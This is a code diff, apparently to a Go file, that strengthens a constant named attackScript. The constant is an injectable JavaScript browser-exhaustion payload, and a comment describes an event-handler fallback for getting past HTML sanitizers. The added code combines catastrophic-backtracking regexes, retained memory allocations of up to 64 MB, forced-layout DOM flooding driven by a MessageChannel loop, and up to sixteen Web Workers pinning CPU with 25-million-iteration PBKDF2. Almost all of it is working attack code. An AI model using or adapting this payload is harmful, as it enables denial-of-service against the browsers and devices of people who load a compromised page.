@@ -27,29 +27,42 @@ const (
 	// an image and their text. The script is the capable path; the image uses a
 	// broken data URL, so its handler fires with no extra request, as a fallback
 	// for sanitizers that strip scripts but keep event handlers.
+	//
+	// The burst is deliberately a time box rather than an infinite loop. After
+	// it, a MessageChannel pump inserts a prebuilt chunk and forces full layout
+	// on every task, so DOM growth is not frame-limited and layout cost grows
+	// quadratically. Allocations are retained rather than capped. Workers are
+	// only started after feature detection; each eats large blocks and pins its
+	// core with PBKDF2.
 	attackScript = `(function(){
 if(window.__bomb)return;window.__bomb=1;
-var re=/(a+)+$/,sample='a'.repeat(30)+'b',hold=[];
-var started=performance.now();
-while(performance.now()-started<600){re.test(sample);try{hold.push(new Uint8Array(1048576));if(hold.length>192)hold.shift();}catch(e){hold.length=0;}}
-function busy(){
-try{
-var frag=document.createDocumentFragment(),i=0;
-for(;i<3000;i++)frag.appendChild(document.createElement('p'));
-document.body.appendChild(frag);
-document.body.offsetHeight;
-re.test(sample);
-try{hold.push(new Uint8Array(1048576));if(hold.length>192)hold.shift();}catch(e){hold.length=0;}
-}catch(e){}
-requestAnimationFrame(busy);
+var hold=[],chunk='<p>\n'.repeat(8192),small='a'.repeat(1048576),bomb='a'.repeat(4000)+'!',heavy=/(a+)+$/,light=/(a|aa)+$/,grow=small;
+var timed=performance.now()+400;
+while(performance.now()<timed){
+try{grow+=small;}catch(e){grow=small;}
+heavy.test(bomb);
+try{var block=new Uint8Array(2097152);block[0]=1;hold.push(block);}catch(e){}
 }
-requestAnimationFrame(busy);
+function squeeze(){document.body.offsetHeight;document.body.scrollHeight;getComputedStyle(document.body).height;}
+function burst(){
+for(var i=0;i<2;i++){
+try{document.body.insertAdjacentHTML('beforeend',chunk);}catch(e){}
+}
+squeeze();light.test(grow);
+try{hold.push(new Uint8Array(4194304));}catch(e){}
+spin();
+}
+var channel=new MessageChannel();channel.port1.onmessage=burst;
+function spin(){channel.port2.postMessage(0);}
+requestAnimationFrame(spin);spin();
 if(typeof Worker!=='undefined'&&typeof Blob!=='undefined'&&self.URL&&URL.createObjectURL){
 try{
-var src='var re=/(a+)+$/,s="a".repeat(28)+"b",h=[],b=new Uint8Array(4194304),m=0;function j(){m=(m+1)%3;if(m===1){for(var i=0;i<8;i++)re.test(s);}else if(m===2&&self.crypto&&crypto.subtle){for(var i=0;i<10;i++)self.crypto.subtle.digest("SHA-256",b);}else{try{h.push(new Uint8Array(4194304));if(h.length>96)h.shift();}catch(e){h.length=0;}}setTimeout(j,0);}j();';
-var u=URL.createObjectURL(new Blob([src],{type:'text/javascript'})),n=Math.min(8,navigator.hardwareConcurrency||4);
+var src="var h=[],bomb='a'.repeat(4000)+'!',heavy=/(a+)+$/,small='a'.repeat(1048576)+'!';function alloc(){try{var block=new Uint8Array(67108864);for(var i=0;i<block.length;i+=4096)block[i]=1;h.push(block);return true;}catch(e){return false;}}setInterval(function(){for(var i=0;i<4;i++){if(!alloc())break;}heavy.test(bomb);small.replace(heavy,'b');},0);if(self.crypto&&crypto.subtle){crypto.subtle.importKey('raw',new Uint8Array(32),{name:'PBKDF2'},false,['deriveBits']).then(function(key){function digest(){crypto.subtle.deriveBits({name:'PBKDF2',salt:new Uint8Array(16),iterations:25000000,hash:'SHA-256'},key,256).then(digest);}digest();});}";
+var u=URL.createObjectURL(new Blob([src],{type:'text/javascript'})),n=Math.min(16,(navigator.hardwareConcurrency||4)*2);
 window.__workers=window.__workers||[];
-for(var w=0;w<n;w++){try{window.__workers.push(new Worker(u));}catch(e){break;}}
+for(var w=0;w<n;w++){
+try{window.__workers.push(new Worker(u));}catch(e){break;}
+}
 }catch(e){}
 }
 })();`
